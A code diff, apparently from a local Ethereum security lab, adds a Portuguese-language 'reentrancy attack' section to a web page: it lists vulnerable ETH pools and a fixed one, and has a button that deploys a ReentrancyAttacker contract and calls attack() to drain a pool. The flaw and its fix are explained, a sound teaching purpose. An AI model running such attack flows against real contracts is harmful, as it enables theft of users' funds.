@@ -44,13 +44,33 @@
   </table>
 </section>
 
+<section>
+  <h2>Ataque 3 — Reentrância (pools de ETH)</h2>
+  <p>Cada pool guarda ETH de várias wallets (bots incluídos). <code>withdraw()</code> manda o ETH
+  antes de zerar o saldo interno — um contrato atacante novo reentra sozinho e drena o resto da
+  pool. A "Pool corrigida" usa <code>nonReentrant</code> + ordem certa (zera antes de mandar).</p>
+  <table>
+    <tr><th>Pool</th><th>Endereço</th><th>Saldo (ETH)</th><th></th></tr>
+    <tr id="row-pool-0"></tr>
+    <tr id="row-pool-1"></tr>
+    <tr id="row-pool-2"></tr>
+    <tr id="row-pool-3"></tr>
+  </table>
+  <h3>Últimas transações nas pools</h3>
+  <div id="pool-log" class="mono"></div>
+</section>
+
 <section><h2>Registro</h2><div id="log" class="mono"></div></section>
 
 <script>
 const $ = (id) => document.getElementById(id);
 const eth = window.ethereum;
 let cfg, me;
-const SEL = { withdrawAll: '0x853828b6', mint: '0x40c10f19', balanceOf: '0x70a08231', owner: '0x8da5cb5b' };
+const SEL = { withdrawAll: '0x853828b6', mint: '0x40c10f19', balanceOf: '0x70a08231', owner: '0x8da5cb5b', attack: '0x9e5faafc' };
+const DEPOSITED_TOPIC = '0x2da466a7b24304f47e87fa2e1e5a81b9831ce54fec19055ce277ca2f39ba42c4';
+const WITHDRAWN_TOPIC = '0x7084f5476618d8e60b11ef0d7d3f06914655adb8793e28ff7f018d4c76d505d5';
+const POOL_NAMES = ['Pool Alfa', 'Pool Beta', 'Pool Gama', 'Pool corrigida'];
+const POOL_KEYS = ['ReentrancyVault#1', 'ReentrancyVault#2', 'ReentrancyVault#3', 'ReentrancyVaultFixed'];
 const pad = (h) => h.replace(/^0x/, '').toLowerCase().padStart(64, '0');
 const toEth = (wei) => (Number(BigInt(wei) / 10n ** 12n) / 1e6).toString();
 const short = (a) => a.slice(0, 8) + '…' + a.slice(-6);
@@ -91,6 +111,7 @@ async function refresh() {
     row.replaceChildren(...cells.map((c) => Object.assign(document.createElement('td'), { textContent: c })), document.createElement('td'));
     row.lastChild.append(btn);
   }
+  await refreshPools();
 }
 
 async function attack(name, to) {
@@ -109,10 +130,61 @@ async function attack(name, to) {
 async function waitReceipt(hash) {
   for (let i = 0; i < 40; i++) {
     const r = await eth.request({ method: 'eth_getTransactionReceipt', params: [hash] });
-    if (r) return log(r.status === '0x1' ? `Tx confirmada (bloco ${parseInt(r.blockNumber, 16)}): SUCESSO` : `Tx confirmada (bloco ${parseInt(r.blockNumber, 16)}): REVERTIDA`, r.status === '0x1' ? 'ok' : 'err');
+    if (r) { log(r.status === '0x1' ? `Tx confirmada (bloco ${parseInt(r.blockNumber, 16)}): SUCESSO` : `Tx confirmada (bloco ${parseInt(r.blockNumber, 16)}): REVERTIDA`, r.status === '0x1' ? 'ok' : 'err'); return r; }
     await new Promise((r) => setTimeout(r, 1500));
   }
   log('Sem recibo ainda; confira no Dora.', 'warn');
+}
+
+// ---- Ataque 3: pools de reentrancia ----
+async function refreshPoolLog() {
+  const addrs = POOL_KEYS.map((k) => cfg.contracts[k]).filter(Boolean);
+  if (!addrs.length) return;
+  const names = Object.fromEntries(POOL_KEYS.map((k, i) => [cfg.contracts[k], POOL_NAMES[i]]).filter(([a]) => a));
+  const latest = parseInt(await eth.request({ method: 'eth_blockNumber' }), 16);
+  const from = '0x' + Math.max(0, latest - 500).toString(16);
+  const lists = await Promise.all(addrs.map((a) =>
+    eth.request({ method: 'eth_getLogs', params: [{ address: a, fromBlock: from, toBlock: 'latest', topics: [[DEPOSITED_TOPIC, WITHDRAWN_TOPIC]] }] })));
+  const entries = lists.flat().map((l) => ({
+    bn: parseInt(l.blockNumber, 16),
+    pool: names[l.address] ?? short(l.address),
+    kind: l.topics[0] === DEPOSITED_TOPIC ? 'depósito' : 'saque',
+    user: '0x' + l.topics[1].slice(26),
+    amount: toEth(l.data),
+  })).sort((a, b) => b.bn - a.bn).slice(0, 25);
+  $('pool-log').replaceChildren(...(entries.length
+    ? entries.map((e) => Object.assign(document.createElement('div'), { textContent: `bloco ${e.bn} · ${e.pool} · ${e.kind} · ${short(e.user)} · ${e.amount} ETH` }))
+    : [Object.assign(document.createElement('div'), { textContent: 'sem transações ainda (ligue os bots: ./lab/manage.sh)' })]));
+}
+async function refreshPools() {
+  for (let i = 0; i < POOL_KEYS.length; i++) {
+    const addr = cfg.contracts[POOL_KEYS[i]], row = $('row-pool-' + i);
+    if (!addr) { row.textContent = `${POOL_NAMES[i]}: não encontrada no deploy.`; continue; }
+    const cells = [POOL_NAMES[i], short(addr), toEth(await getBalance(addr))];
+    const btn = document.createElement('button'); btn.textContent = 'Atacar com contrato reentrante'; btn.className = 'bad';
+    btn.onclick = () => attackPool(POOL_NAMES[i], addr);
+    row.replaceChildren(...cells.map((c) => Object.assign(document.createElement('td'), { textContent: c })), document.createElement('td'));
+    row.lastChild.append(btn);
+  }
+  await refreshPoolLog();
+}
+async function attackPool(name, pool) {
+  try {
+    // Atacante SEMPRE novo (nunca reaproveitado): reentryCount e' vitalicio no contrato.
+    log(`[${name}] Implantando um ReentrancyAttacker novo apontando para ${short(pool)}…`);
+    const art = await (await fetch('/artifact/ReentrancyAttacker.json')).json();
+    const data = art.bytecode.object + pad(pool);
+    const deployHash = await eth.request({ method: 'eth_sendTransaction', params: [{ from: me, data }] });
+    log(`Tx de deploy enviada: ${deployHash}`);
+    const receipt = await waitReceipt(deployHash);
+    if (!receipt?.contractAddress) { log('Sem endereço do atacante (recibo sem contractAddress).', 'err'); return; }
+    log(`Atacante implantado em ${receipt.contractAddress}.`, 'ok');
+    const value = '0x' + (10n ** 18n).toString(16); // 1 ETH
+    const hash = await eth.request({ method: 'eth_sendTransaction', params: [{ from: me, to: receipt.contractAddress, data: SEL.attack, value, gas: '0x7a1200' }] });
+    log(`Tx de ataque (attack()) enviada: ${hash}`);
+    await waitReceipt(hash);
+  } catch (e) { log(`Cancelado/erro: ${e.message}`, 'err'); }
+  await refreshPools();
 }
 
 $('connect').onclick = () => connect().catch((e) => log(e.message, 'err'));
